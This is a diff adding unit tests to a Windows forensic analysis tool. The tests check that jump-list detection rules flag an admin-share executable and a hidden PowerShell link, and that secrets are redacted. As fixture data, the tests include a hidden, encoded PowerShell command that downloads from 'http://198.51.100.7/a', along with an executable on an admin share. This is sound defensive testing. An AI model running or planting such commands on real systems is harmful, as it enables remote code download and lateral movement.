@@ -176,6 +176,28 @@ class Windows(_ti.Investigate):
         tl = [e for e in rep["timeline"] if e["kind"] == "win.recycled"]
         self.assertEqual([e["when_utc"][:19] for e in tl], ["2024-06-01T03:04:05"])
 
+    def _cd_lnk(self, path, args=None):
+        t = W.ft(2024, 6, 1, 3, 4, 5)
+        return W.build_lnk(local_path=path, created=t, accessed=t, written=t, size=4096, args=args)
+
+    def test_custom_destinations_jump_list(self):
+        ts, rep = self._go(W.custom_dest([("custom", "Servers", [self._cd_lnk("\\\\10.0.0.5\\C$\\Windows\\Temp\\svc.exe")]), ("known", 2),
+                                          ("tasks", [self._cd_lnk("C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                                                                  "-w hidden -enc SQBFAFgA -Password Hunter2pass; iwr http://198.51.100.7/a")])]))
+        self.assertEqual(ts["e0.classify"]["result"]["result"]["output"]["evidence_type"], "windows_custom_destinations")
+        self.assertEqual(ts["e0.windows"]["state"], "completed")
+        f = {x["rule"]: x for x in rep["findings"] if x["rule"]}
+        self.assertEqual(sorted(f), ["jumplist_admin_share", "jumplist_link_script_host_args", "jumplist_user_writable_executable"])   # the share path is also under Windows\\Temp
+        self.assertEqual(f["jumplist_admin_share"]["basis"][0]["locator"], "category 1 (Servers) entry 1")
+        self.assertEqual(f["jumplist_link_script_host_args"]["basis"][0]["locator"], "category 3 (user tasks) entry 1")
+        self.assertTrue(all(x["explanation"]["catalogued"] for x in f.values()))
+        self.assertNotIn("Hunter2pass", repr(rep))
+        self.assertTrue(any("no time of its own" in w for w in rep["limitations"]))
+
+    def test_custom_destinations_ordinary_links_are_quiet(self):
+        _, rep = self._go(W.custom_dest([("custom", "Recent projects", [self._cd_lnk("C:\\Projects\\plan.docx")]), ("known", 1)]))
+        self.assertEqual([x["rule"] for x in rep["findings"] if x["rule"]], [])
+
     def test_scheduled_tasks(self):
         ts, rep = self._go(W.task_xml(command="C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", hidden=True, date="2024-06-01T03:04:05Z",
                                       arguments="-w hidden -enc SQBFAFgA -Password Hunter2pass; iwr http://198.51.100.7/a", uri="\\Updater"))
